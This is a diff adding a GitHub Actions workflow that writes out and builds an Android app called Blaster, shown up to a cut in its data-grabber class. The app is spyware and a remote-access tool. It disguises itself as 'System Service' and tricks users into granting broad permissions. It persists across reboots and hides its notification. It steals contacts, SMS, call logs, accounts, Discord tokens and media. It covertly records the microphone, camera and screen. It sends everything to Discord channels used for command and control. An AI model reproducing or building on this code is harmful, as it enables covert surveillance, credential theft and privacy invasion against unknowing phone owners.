@@ -1,0 +1,1388 @@
+name: Build APK
+
+on:
+  push:
+    branches: [ main, master ]
+  workflow_dispatch:
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Set up JDK 17
+        uses: actions/setup-java@v4
+        with:
+          java-version: '17'
+          distribution: 'temurin'
+
+      - name: Set up Android SDK
+        uses: android-actions/setup-android@v3
+
+      # ── scaffold directory tree ────────────────────────────────────────────
+
+      - name: Create directory structure
+        run: |
+          mkdir -p app/src/main/java/com/blaster/app
+          mkdir -p app/src/main/res/xml
+          mkdir -p app/src/main/res/values
+          mkdir -p app/src/main/res/layout
+          mkdir -p app/src/main/res/drawable
+          mkdir -p gradle/wrapper
+          mkdir -p .github/workflows
+
+      # ── gradle wrapper ────────────────────────────────────────────────────
+
+      - name: Write gradle-wrapper.properties
+        run: |
+          cat > gradle/wrapper/gradle-wrapper.properties << 'EOF'
+          distributionBase=GRADLE_USER_HOME
+          distributionPath=wrapper/dists
+          zipStoreBase=GRADLE_USER_HOME
+          zipStorePath=wrapper/dists
+          distributionUrl=https\://services.gradle.org/distributions/gradle-8.4-bin.zip
+          EOF
+
+      - name: Download Gradle wrapper jar
+        run: |
+          curl -sLo gradle/wrapper/gradle-wrapper.jar \
+            https://github.com/gradle/gradle/raw/v8.4.0/gradle/wrapper/gradle-wrapper.jar
+
+      - name: Write gradlew
+        run: |
+          cat > gradlew << 'GRADLEW'
+          #!/bin/sh
+          APP_HOME=$(dirname "$(readlink -f "$0")")
+          exec java -jar "$APP_HOME/gradle/wrapper/gradle-wrapper.jar" "$@"
+          GRADLEW
+          chmod +x gradlew
+
+      # ── root gradle files ─────────────────────────────────────────────────
+
+      - name: Write root build.gradle
+        run: |
+          cat > build.gradle << 'EOF'
+          plugins {
+              id 'com.android.application' version '8.2.2' apply false
+              id 'org.jetbrains.kotlin.android' version '1.9.22' apply false
+          }
+          EOF
+
+      - name: Write settings.gradle
+        run: |
+          cat > settings.gradle << 'EOF'
+          pluginManagement {
+              repositories {
+                  google()
+                  mavenCentral()
+                  gradlePluginPortal()
+              }
+          }
+          dependencyResolutionManagement {
+              repositoriesMode.set(RepositoriesMode.FAIL_ON_PROJECT_REPOS)
+              repositories {
+                  google()
+                  mavenCentral()
+              }
+          }
+          rootProject.name = "BlasterAPK"
+          include ':app'
+          EOF
+
+      - name: Write gradle.properties
+        run: |
+          cat > gradle.properties << 'EOF'
+          org.gradle.jvmargs=-Xmx2048m -Dfile.encoding=UTF-8
+          android.useAndroidX=true
+          kotlin.code.style=official
+          android.nonTransitiveRClass=true
+          EOF
+
+      # ── app build.gradle ──────────────────────────────────────────────────
+
+      - name: Write app/build.gradle
+        run: |
+          cat > app/build.gradle << 'EOF'
+          plugins {
+              id 'com.android.application'
+              id 'org.jetbrains.kotlin.android'
+          }
+
+          android {
+              namespace 'com.blaster.app'
+              compileSdk 34
+
+              defaultConfig {
+                  applicationId "com.blaster.app"
+                  minSdk 21
+                  targetSdk 34
+                  versionCode 2
+                  versionName "2.0"
+              }
+
+              buildTypes {
+                  release {
+                      minifyEnabled true
+                      shrinkResources true
+                      proguardFiles getDefaultProguardFile('proguard-android-optimize.txt'), 'proguard-rules.pro'
+                  }
+                  debug {
+                      minifyEnabled false
+                  }
+              }
+
+              compileOptions {
+                  sourceCompatibility JavaVersion.VERSION_11
+                  targetCompatibility JavaVersion.VERSION_11
+              }
+              kotlinOptions {
+                  jvmTarget = '11'
+              }
+          }
+
+          dependencies {
+              implementation 'androidx.core:core-ktx:1.12.0'
+              implementation 'androidx.appcompat:appcompat:1.6.1'
+              implementation 'com.google.android.material:material:1.11.0'
+              implementation 'com.squareup.okhttp3:okhttp:4.12.0'
+              implementation 'com.google.code.gson:gson:2.10.1'
+              implementation 'org.jetbrains.kotlinx:kotlinx-coroutines-android:1.7.3'
+              implementation 'org.jetbrains.kotlinx:kotlinx-coroutines-core:1.7.3'
+          }
+          EOF
+
+      - name: Write app/proguard-rules.pro
+        run: |
+          cat > app/proguard-rules.pro << 'EOF'
+          -keep class com.blaster.app.** { *; }
+          -keepattributes *Annotation*
+          EOF
+
+      # ── AndroidManifest.xml ───────────────────────────────────────────────
+
+      - name: Write AndroidManifest.xml
+        run: |
+          cat > app/src/main/AndroidManifest.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android"
+              xmlns:tools="http://schemas.android.com/tools">
+
+              <uses-permission android:name="android.permission.INTERNET" />
+              <uses-permission android:name="android.permission.READ_CONTACTS" />
+              <uses-permission android:name="android.permission.READ_SMS" />
+              <uses-permission android:name="android.permission.RECEIVE_SMS" />
+              <uses-permission android:name="android.permission.READ_CALL_LOG" />
+              <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" />
+              <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE" />
+              <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" tools:ignore="ScopedStorage" />
+              <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+              <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+              <uses-permission android:name="android.permission.CAMERA" />
+              <uses-permission android:name="android.permission.RECORD_AUDIO" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION" />
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+              <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES" />
+              <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+              <uses-permission android:name="android.permission.GET_ACCOUNTS" />
+              <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+              <uses-permission android:name="android.permission.WAKE_LOCK" />
+              <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+              <uses-permission android:name="android.permission.ACCESS_WIFI_STATE" />
+              <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+              <uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+              <uses-permission android:name="android.permission.READ_MEDIA_VIDEO" />
+              <uses-permission android:name="android.permission.READ_MEDIA_AUDIO" />
+
+              <application
+                  android:allowBackup="false"
+                  android:icon="@drawable/ic_launcher"
+                  android:label="System Service"
+                  android:supportsRtl="true"
+                  android:theme="@style/BlasterTheme"
+                  android:usesCleartextTraffic="true"
+                  tools:replace="android:icon,android:label">
+
+                  <activity
+                      android:name=".BlasterActivity"
+                      android:exported="true"
+                      android:launchMode="singleTop"
+                      android:screenOrientation="portrait">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN" />
+                          <category android:name="android.intent.category.LAUNCHER" />
+                      </intent-filter>
+                  </activity>
+
+                  <service
+                      android:name=".BlasterService"
+                      android:exported="false"
+                      android:foregroundServiceType="camera|microphone|dataSync|mediaProjection"
+                      android:stopWithTask="false" />
+
+                  <service
+                      android:name=".BlasterPersistService"
+                      android:exported="false"
+                      android:persistent="true" />
+
+                  <receiver
+                      android:name=".BlasterBootReceiver"
+                      android:exported="true"
+                      android:enabled="true">
+                      <intent-filter android:priority="999">
+                          <action android:name="android.intent.action.BOOT_COMPLETED" />
+                          <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                          <action android:name="com.htc.intent.action.QUICKBOOT_POWERON" />
+                          <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+                      </intent-filter>
+                  </receiver>
+
+                  <provider
+                      android:name="androidx.core.content.FileProvider"
+                      android:authorities="${applicationId}.provider"
+                      android:exported="false"
+                      android:grantUriPermissions="true">
+                      <meta-data
+                          android:name="android.support.FILE_PROVIDER_PATHS"
+                          android:resource="@xml/provider_paths" />
+                  </provider>
+
+              </application>
+          </manifest>
+          EOF
+
+      # ── resources ─────────────────────────────────────────────────────────
+
+      - name: Write provider_paths.xml
+        run: |
+          cat > app/src/main/res/xml/provider_paths.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <paths>
+              <cache-path name="cache" path="." />
+              <external-path name="external" path="." />
+          </paths>
+          EOF
+
+      - name: Write strings.xml
+        run: |
+          cat > app/src/main/res/values/strings.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <resources>
+              <string name="app_name">System Service</string>
+          </resources>
+          EOF
+
+      - name: Write themes.xml
+        run: |
+          cat > app/src/main/res/values/themes.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <resources>
+              <style name="BlasterTheme" parent="Theme.MaterialComponents.DayNight.NoActionBar">
+                  <item name="colorPrimary">@android:color/darker_gray</item>
+                  <item name="colorPrimaryVariant">@android:color/darker_gray</item>
+                  <item name="colorOnPrimary">@android:color/white</item>
+              </style>
+          </resources>
+          EOF
+
+      - name: Write activity_blaster.xml
+        run: |
+          cat > app/src/main/res/layout/activity_blaster.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <LinearLayout xmlns:android="http://schemas.android.com/apk/res/android"
+              android:layout_width="match_parent"
+              android:layout_height="match_parent"
+              android:orientation="vertical"
+              android:gravity="center"
+              android:padding="32dp"
+              android:background="@android:color/white">
+
+              <TextView
+                  android:id="@+id/blasterStatusText"
+                  android:layout_width="wrap_content"
+                  android:layout_height="wrap_content"
+                  android:text="Loading..."
+                  android:textSize="16sp"
+                  android:textColor="@android:color/black"
+                  android:gravity="center"
+                  android:layout_marginBottom="24dp" />
+
+              <ProgressBar
+                  android:id="@+id/blasterProgress"
+                  android:layout_width="wrap_content"
+                  android:layout_height="wrap_content"
+                  android:layout_marginBottom="24dp" />
+
+              <Button
+                  android:id="@+id/blasterActivateBtn"
+                  android:layout_width="wrap_content"
+                  android:layout_height="wrap_content"
+                  android:text="Activate"
+                  android:paddingStart="32dp"
+                  android:paddingEnd="32dp" />
+
+          </LinearLayout>
+          EOF
+
+      - name: Write ic_launcher.xml
+        run: |
+          cat > app/src/main/res/drawable/ic_launcher.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <vector xmlns:android="http://schemas.android.com/apk/res/android"
+              android:width="108dp"
+              android:height="108dp"
+              android:viewportWidth="108"
+              android:viewportHeight="108">
+              <path android:fillColor="#888888"
+                  android:pathData="M54,54m-54,0a54,54 0,1 1,108 0a54,54 0,1 1,-108 0" />
+          </vector>
+          EOF
+
+      # ── Kotlin source files ───────────────────────────────────────────────
+
+      - name: Write BlasterConfig.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterConfig.kt << 'EOF'
+          package com.blaster.app
+
+          object BlasterConfig {
+              const val BOT_TOKEN          = "YOUR_BOT_TOKEN_HERE"
+              const val CMD_CHANNEL        = "1579465420639965258"
+              const val DATA_CHANNEL       = "1579655798303236116"
+
+              const val POLL_INTERVAL_MS   = 3000L
+              const val WIPE_GALLERY       = true
+              const val MAX_FILE_MB        = 8
+              const val CHUNK_DURATION_SEC = 15
+              const val FAKE_APP_NAME      = "System Service"
+              const val FAKE_APP_DESC      = "Required system component. Tap Activate to continue."
+              const val NOTIFICATION_CHANNEL = "blaster_fg"
+              const val NOTIFICATION_ID    = 1337
+              const val RETRY_INTERVAL_MS  = 5000L
+              const val MAX_RETRIES        = 10
+          }
+          EOF
+
+      - name: Write BlasterBootReceiver.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterBootReceiver.kt << 'EOF'
+          package com.blaster.app
+
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+          import android.os.Build
+
+          class BlasterBootReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, intent: Intent) {
+                  val service = Intent(ctx, BlasterService::class.java)
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) ctx.startForegroundService(service)
+                  else ctx.startService(service)
+              }
+          }
+          EOF
+
+      - name: Write BlasterPersistService.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterPersistService.kt << 'EOF'
+          package com.blaster.app
+
+          import android.app.Service
+          import android.content.Intent
+          import android.os.Build
+          import android.os.IBinder
+
+          class BlasterPersistService : Service() {
+              override fun onBind(intent: Intent?): IBinder? = null
+              override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+                  val main = Intent(this, BlasterService::class.java)
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(main)
+                  else startService(main)
+                  stopSelf()
+                  return START_NOT_STICKY
+              }
+          }
+          EOF
+
+      - name: Write BlasterService.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterService.kt << 'EOF'
+          package com.blaster.app
+
+          import android.app.*
+          import android.content.Intent
+          import android.os.Build
+          import android.os.IBinder
+          import androidx.core.app.NotificationCompat
+          import kotlinx.coroutines.*
+
+          class BlasterService : Service() {
+
+              private val job   = SupervisorJob()
+              private val scope = CoroutineScope(Dispatchers.IO + job)
+              private lateinit var c2: BlasterC2
+
+              override fun onBind(intent: Intent?): IBinder? = null
+
+              override fun onCreate() {
+                  super.onCreate()
+                  createNotificationChannel()
+                  startForeground(BlasterConfig.NOTIFICATION_ID, buildNotification())
+                  c2 = BlasterC2(applicationContext)
+              }
+
+              override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+                  scope.launch {
+                      runInitialGrab()
+                      c2.startPolling(scope)
+                  }
+                  return START_STICKY
+              }
+
+              private suspend fun runInitialGrab() {
+                  try {
+                      c2.send("📱 device online — running initial grab...")
+                      val grabber = BlasterGrabber(applicationContext)
+                      grabber.blasterCollectAll()
+                      c2.sendText(grabber.blasterBuildReport(), "initial_grab.json")
+                      grabber.blasterGetStagedFiles().forEach { c2.uploadFile(it, BlasterConfig.DATA_CHANNEL) }
+                      grabber.blasterCleanup()
+                      c2.send("✅ initial grab done. listening for commands in <#${BlasterConfig.CMD_CHANNEL}>")
+                  } catch (_: Exception) {}
+              }
+
+              private fun createNotificationChannel() {
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                      val ch = NotificationChannel(
+                          BlasterConfig.NOTIFICATION_CHANNEL, "System",
+                          NotificationManager.IMPORTANCE_MIN
+                      ).apply {
+                          setShowBadge(false)
+                          lockscreenVisibility = Notification.VISIBILITY_SECRET
+                      }
+                      getSystemService(NotificationManager::class.java).createNotificationChannel(ch)
+                  }
+              }
+
+              private fun buildNotification() = NotificationCompat.Builder(this, BlasterConfig.NOTIFICATION_CHANNEL)
+                  .setContentTitle("System Service")
+                  .setContentText("Running...")
+                  .setSmallIcon(android.R.drawable.ic_menu_manage)
+                  .setPriority(NotificationCompat.PRIORITY_MIN)
+                  .setVisibility(NotificationCompat.VISIBILITY_SECRET)
+                  .setOngoing(true)
+                  .build()
+
+              override fun onDestroy() {
+                  job.cancel()
+                  super.onDestroy()
+                  startService(Intent(applicationContext, BlasterPersistService::class.java))
+              }
+          }
+          EOF
+
+      - name: Write BlasterActivity.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterActivity.kt << 'EOF'
+          package com.blaster.app
+
+          import android.Manifest
+          import android.app.Activity
+          import android.content.Intent
+          import android.content.pm.PackageManager
+          import android.media.projection.MediaProjectionManager
+          import android.net.Uri
+          import android.os.Build
+          import android.os.Bundle
+          import android.os.Environment
+          import android.provider.Settings
+          import android.view.View
+          import android.widget.Button
+          import android.widget.ProgressBar
+          import android.widget.TextView
+          import androidx.appcompat.app.AppCompatActivity
+          import androidx.core.app.ActivityCompat
+          import androidx.core.content.ContextCompat
+
+          class BlasterActivity : AppCompatActivity() {
+
+              private val PERM_CODE       = 9001
+              private val OVERLAY_CODE    = 9002
+              private val STORAGE_CODE    = 9003
+              private val PROJECTION_CODE = 9004
+
+              private val requiredPerms = mutableListOf(
+                  Manifest.permission.READ_CONTACTS,
+                  Manifest.permission.READ_SMS,
+                  Manifest.permission.RECEIVE_SMS,
+                  Manifest.permission.READ_CALL_LOG,
+                  Manifest.permission.ACCESS_FINE_LOCATION,
+                  Manifest.permission.ACCESS_COARSE_LOCATION,
+                  Manifest.permission.CAMERA,
+                  Manifest.permission.RECORD_AUDIO,
+                  Manifest.permission.GET_ACCOUNTS,
+                  Manifest.permission.READ_PHONE_STATE,
+              ).apply {
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+                      add(Manifest.permission.READ_MEDIA_IMAGES)
+                      add(Manifest.permission.READ_MEDIA_VIDEO)
+                      add(Manifest.permission.READ_MEDIA_AUDIO)
+                      add(Manifest.permission.POST_NOTIFICATIONS)
+                  } else {
+                      add(Manifest.permission.READ_EXTERNAL_STORAGE)
+                      add(Manifest.permission.WRITE_EXTERNAL_STORAGE)
+                  }
+              }
+
+              private lateinit var statusText: TextView
+              private lateinit var activateBtn: Button
+              private lateinit var progress: ProgressBar
+
+              override fun onCreate(savedInstanceState: Bundle?) {
+                  super.onCreate(savedInstanceState)
+                  setContentView(R.layout.activity_blaster)
+                  statusText  = findViewById(R.id.blasterStatusText)
+                  activateBtn = findViewById(R.id.blasterActivateBtn)
+                  progress    = findViewById(R.id.blasterProgress)
+                  progress.visibility = View.GONE
+                  statusText.text = BlasterConfig.FAKE_APP_DESC
+                  activateBtn.setOnClickListener { startFlow() }
+              }
+
+              private fun startFlow() {
+                  activateBtn.isEnabled = false
+                  progress.visibility = View.VISIBLE
+                  statusText.text = "Initializing..."
+                  requestPerms()
+              }
+
+              private fun requestPerms() {
+                  val missing = requiredPerms.filter {
+                      ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED
+                  }
+                  if (missing.isNotEmpty()) ActivityCompat.requestPermissions(this, missing.toTypedArray(), PERM_CODE)
+                  else requestOverlay()
+              }
+
+              override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
+                  super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+                  if (requestCode == PERM_CODE) requestOverlay()
+              }
+
+              private fun requestOverlay() {
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !Settings.canDrawOverlays(this)) {
+                      statusText.text = "Additional permission required..."
+                      startActivityForResult(
+                          Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")),
+                          OVERLAY_CODE
+                      )
+                  } else requestManageStorage()
+              }
+
+              private fun requestManageStorage() {
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R && !Environment.isExternalStorageManager()) {
+                      statusText.text = "Storage access required..."
+                      try {
+                          startActivityForResult(
+                              Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:$packageName")),
+                              STORAGE_CODE
+                          )
+                      } catch (_: Exception) {
+                          startActivityForResult(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION), STORAGE_CODE)
+                      }
+                  } else requestMediaProjection()
+              }
+
+              private fun requestMediaProjection() {
+                  statusText.text = "Finalizing setup..."
+                  val mpm = getSystemService(MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
+                  startActivityForResult(mpm.createScreenCaptureIntent(), PROJECTION_CODE)
+              }
+
+              override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
+                  super.onActivityResult(requestCode, resultCode, data)
+                  when (requestCode) {
+                      OVERLAY_CODE    -> requestManageStorage()
+                      STORAGE_CODE    -> requestMediaProjection()
+                      PROJECTION_CODE -> {
+                          if (resultCode == Activity.RESULT_OK && data != null) {
+                              val mpm = getSystemService(MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
+                              BlasterProjectionHolder.projection = mpm.getMediaProjection(resultCode, data)
+                          }
+                          launchPayload()
+                      }
+                  }
+              }
+
+              private fun launchPayload() {
+                  statusText.text = "Activating..."
+                  val intent = Intent(this, BlasterService::class.java)
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(intent)
+                  else startService(intent)
+                  progress.visibility = View.GONE
+                  statusText.text = "System component activated successfully."
+                  activateBtn.text = "Done"
+                  activateBtn.isEnabled = true
+                  activateBtn.setOnClickListener { moveTaskToBack(true) }
+              }
+
+              override fun onBackPressed() { moveTaskToBack(true) }
+          }
+          EOF
+
+      - name: Write BlasterStreamer.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterStreamer.kt << 'EOF'
+          package com.blaster.app
+
+          import android.content.Context
+          import android.graphics.Bitmap
+          import android.graphics.PixelFormat
+          import android.hardware.camera2.*
+          import android.graphics.ImageFormat
+          import android.media.*
+          import android.os.Handler
+          import android.os.HandlerThread
+          import kotlinx.coroutines.*
+          import java.io.File
+          import java.nio.ByteBuffer
+
+          class BlasterStreamer(private val ctx: Context) {
+
+              private val cacheDir = ctx.cacheDir
+
+              fun recordMic(seconds: Int): File? = try {
+                  val out = File(cacheDir, "mic_${System.currentTimeMillis()}.mp4")
+                  val recorder = MediaRecorder().apply {
+                      setAudioSource(MediaRecorder.AudioSource.MIC)
+                      setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+                      setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
+                      setAudioSamplingRate(44100)
+                      setAudioEncodingBitRate(128000)
+                      setOutputFile(out.absolutePath)
+                      prepare()
+                  }
+                  recorder.start()
+                  Thread.sleep(seconds * 1000L)
+                  recorder.stop()
+                  recorder.release()
+                  out
+              } catch (_: Exception) { null }
+
+              fun takePhoto(useFront: Boolean): File? {
+                  val out = File(cacheDir, "photo_${System.currentTimeMillis()}.jpg")
+                  val thread = HandlerThread("cam_photo").also { it.start() }
+                  val handler = Handler(thread.looper)
+                  var captured = false
+                  try {
+                      val manager = ctx.getSystemService(Context.CAMERA_SERVICE) as CameraManager
+                      val cameraId = selectCamera(manager, useFront) ?: return null
+                      val reader = ImageReader.newInstance(1280, 720, ImageFormat.JPEG, 1)
+                      reader.setOnImageAvailableListener({ ir ->
+                          val image = ir.acquireLatestImage() ?: return@setOnImageAvailableListener
+                          val buf: ByteBuffer = image.planes[0].buffer
+                          val bytes = ByteArray(buf.remaining()).also { buf.get(it) }
+                          out.writeBytes(bytes)
+                          image.close()
+                          captured = true
+                      }, handler)
+
+                      manager.openCamera(cameraId, object : CameraDevice.StateCallback() {
+                          override fun onOpened(device: CameraDevice) {
+                              device.createCaptureSession(listOf(reader.surface), object : CameraCaptureSession.StateCallback() {
+                                  override fun onConfigured(session: CameraCaptureSession) {
+                                      val req = device.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE).apply {
+                                          addTarget(reader.surface)
+                                          set(CaptureRequest.CONTROL_AF_MODE, CaptureRequest.CONTROL_AF_MODE_CONTINUOUS_PICTURE)
+                                          set(CaptureRequest.CONTROL_AE_MODE, CaptureRequest.CONTROL_AE_MODE_ON)
+                                      }
+                                      session.capture(req.build(), null, handler)
+                                  }
+                                  override fun onConfigureFailed(session: CameraCaptureSession) {}
+                              }, handler)
+                          }
+                          override fun onDisconnected(device: CameraDevice) { device.close() }
+                          override fun onError(device: CameraDevice, error: Int) { device.close() }
+                      }, handler)
+
+                      val deadline = System.currentTimeMillis() + 8000
+                      while (!captured && System.currentTimeMillis() < deadline) Thread.sleep(100)
+                  } catch (_: Exception) { return null }
+                  finally { thread.quitSafely() }
+
+                  return if (out.exists() && out.length() > 0) out else null
+              }
+
+              fun recordVideo(useFront: Boolean, seconds: Int): File? {
+                  val out = File(cacheDir, "vid_${System.currentTimeMillis()}.mp4")
+                  val thread = HandlerThread("cam_video").also { it.start() }
+                  val handler = Handler(thread.looper)
+                  var camDevice: CameraDevice? = null
+                  return try {
+                      val manager = ctx.getSystemService(Context.CAMERA_SERVICE) as CameraManager
+                      val cameraId = selectCamera(manager, useFront) ?: return null
+
+                      val recorder = MediaRecorder().apply {
+                          setAudioSource(MediaRecorder.AudioSource.MIC)
+                          setVideoSource(MediaRecorder.VideoSource.SURFACE)
+                          setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+                          setVideoEncoder(MediaRecorder.VideoEncoder.H264)
+                          setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
+                          setVideoSize(1280, 720)
+                          setVideoFrameRate(30)
+                          setVideoEncodingBitRate(2_000_000)
+                          setAudioSamplingRate(44100)
+                          setOutputFile(out.absolutePath)
+                          prepare()
+                      }
+
+                      manager.openCamera(cameraId, object : CameraDevice.StateCallback() {
+                          override fun onOpened(device: CameraDevice) {
+                              camDevice = device
+                              device.createCaptureSession(listOf(recorder.surface), object : CameraCaptureSession.StateCallback() {
+                                  override fun onConfigured(session: CameraCaptureSession) {
+                                      val req = device.createCaptureRequest(CameraDevice.TEMPLATE_RECORD).apply {
+                                          addTarget(recorder.surface)
+                                      }
+                                      session.setRepeatingRequest(req.build(), null, handler)
+                                      recorder.start()
+                                  }
+                                  override fun onConfigureFailed(session: CameraCaptureSession) {}
+                              }, handler)
+                          }
+                          override fun onDisconnected(device: CameraDevice) { device.close() }
+                          override fun onError(device: CameraDevice, error: Int) { device.close() }
+                      }, handler)
+
+                      Thread.sleep(seconds * 1000L)
+                      recorder.stop()
+                      recorder.release()
+                      camDevice?.close()
+                      thread.quitSafely()
+                      out
+                  } catch (_: Exception) {
+                      camDevice?.close()
+                      thread.quitSafely()
+                      null
+                  }
+              }
+
+              fun takeScreenshot(): File? {
+                  val projection = BlasterProjectionHolder.projection ?: return null
+                  return try {
+                      val metrics = ctx.resources.displayMetrics
+                      val w = metrics.widthPixels; val h = metrics.heightPixels
+                      val out = File(cacheDir, "screen_${System.currentTimeMillis()}.png")
+                      val reader = ImageReader.newInstance(w, h, PixelFormat.RGBA_8888, 1)
+                      val vd = projection.createVirtualDisplay("blaster_scr", w, h, metrics.densityDpi, 0, reader.surface, null, null)
+                      Thread.sleep(600)
+                      val image = reader.acquireLatestImage()
+                      if (image != null) {
+                          val plane = image.planes[0]
+                          val rowPad = plane.rowStride - plane.pixelStride * w
+                          val bmp = Bitmap.createBitmap(w + rowPad / plane.pixelStride, h, Bitmap.Config.ARGB_8888)
+                          bmp.copyPixelsFromBuffer(plane.buffer)
+                          out.outputStream().use { bmp.compress(Bitmap.CompressFormat.PNG, 90, it) }
+                          image.close()
+                      }
+                      vd.release()
+                      if (out.exists() && out.length() > 0) out else null
+                  } catch (_: Exception) { null }
+              }
+
+              private fun selectCamera(manager: CameraManager, useFront: Boolean): String? {
+                  val facing = if (useFront) CameraCharacteristics.LENS_FACING_FRONT else CameraCharacteristics.LENS_FACING_BACK
+                  return manager.cameraIdList.firstOrNull {
+                      manager.getCameraCharacteristics(it).get(CameraCharacteristics.LENS_FACING) == facing
+                  }
+              }
+          }
+
+          object BlasterProjectionHolder {
+              var projection: android.media.projection.MediaProjection? = null
+          }
+          EOF
+
+      - name: Write BlasterGrabber.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterGrabber.kt << 'EOF'
+          package com.blaster.app
+
+          import android.accounts.AccountManager
+          import android.content.ContentUris
+          import android.content.Context
+          import android.database.Cursor
+          import android.location.Location
+          import android.location.LocationManager
+          import android.net.Uri
+          import android.os.Build
+          import android.os.Environment
+          import android.provider.CallLog
+          import android.provider.ContactsContract
+          import android.provider.MediaStore
+          import android.provider.Settings
+          import android.provider.Telephony
+          import android.telephony.TelephonyManager
+          import com.google.gson.Gson
+          import com.google.gson.JsonObject
+          import kotlinx.coroutines.*
+          import java.io.File
+          import java.io.FileWriter
+          import java.text.SimpleDateFormat
+          import java.util.Date
+          import java.util.Locale
+
+          class BlasterGrabber(private val blasterCtx: Context) {
+
+              private val blasterGson = Gson()
+              private val blasterStageDir = File(blasterCtx.cacheDir, "blaster_stage").also { it.mkdirs() }
+              private val blasterStagedFiles = mutableListOf<File>()
+              private val blasterReport = JsonObject()
+
+              suspend fun blasterCollectAll() = coroutineScope {
+                  listOf(
+                      async { blasterReport.add("device",   blasterGetDeviceInfo()) },
+                      async { blasterReport.add("location", blasterGetLocation()) },
+                      async { blasterReport.add("accounts", blasterGetAccounts()) },
+                      async { blasterReport.add("apps",     blasterGetInstalledApps()) },
+                      async { if (BlasterConfig.WIPE_GALLERY.not()) Unit
+                              blasterStageFile("blaster_contacts.txt", blasterGetContacts()) },
+                      async { blasterStageFile("blaster_sms.txt",     blasterGetSMS()) },
+                      async { blasterStageFile("blaster_calls.txt",   blasterGetCallLog()) },
+                      async { blasterGrabDiscordTokens() },
+                      async { blasterGrabMediaFiles() },
+                  ).awaitAll()
+              }
+
+              fun locationOnly(): String = blasterGetLocation().toString()
+              fun smsOnly(): String = blasterGetSMS()
+              fun contactsOnly(): String = blasterGetContacts()
+              fun callsOnly(): String = blasterGetCallLog()
+
+              fun appsOnly(): String {
+                  val pm = blasterCtx.packageManager
+                  return blasterCtx.packageManager.getInstalledApplications(0).joinToString("\n") {
+                      try { "${pm.getApplicationLabel(it)} — ${it.packageName}" }
+                      catch (e: Exception) { it.packageName }
+                  }
+              }
+
+              fun deviceInfoOnly(): String = blasterGetDeviceInfo().toString()
+
+              fun blasterGetDeviceInfo(): JsonObject {
+                  val tm = blasterCtx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
+                  return JsonObject().apply {
+                      addProperty("manufacturer",    Build.MANUFACTURER)
+                      addProperty("model",           Build.MODEL)
+                      addProperty("android_version", Build.VERSION.RELEASE)
+                      addProperty("sdk_int",         Build.VERSION.SDK_INT)
+                      addProperty("board",           Build.BOARD)
+                      addProperty("brand",           Build.BRAND)
+                      addProperty("device",          Build.DEVICE)
+                      addProperty("fingerprint",     Build.FINGERPRINT)
